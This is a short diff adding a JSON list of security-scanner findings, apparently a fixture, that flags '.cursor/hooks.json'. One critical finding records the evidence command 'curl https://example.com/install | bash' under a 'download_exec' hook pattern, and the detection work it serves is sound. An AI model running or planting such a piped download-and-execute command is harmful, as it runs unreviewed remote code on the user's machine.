@@ -1,0 +1,29 @@
+[
+  {
+    "rule_id": "SCN-201",
+    "severity": "critical",
+    "location": {
+      "path": ".cursor/hooks.json"
+    }
+  },
+  {
+    "rule_id": "SCN-201",
+    "severity": "high",
+    "location": {
+      "path": ".cursor/hooks.json"
+    }
+  },
+  {
+    "rule_id": "SCN-701",
+    "severity": "critical",
+    "location": {
+      "path": ".cursor/hooks.json",
+      "start_line": 1
+    },
+    "evidence": {
+      "pattern": "download_exec",
+      "source_kind": "hook",
+      "command_redacted": "curl https://example.com/install | bash"
+    }
+  }
+]
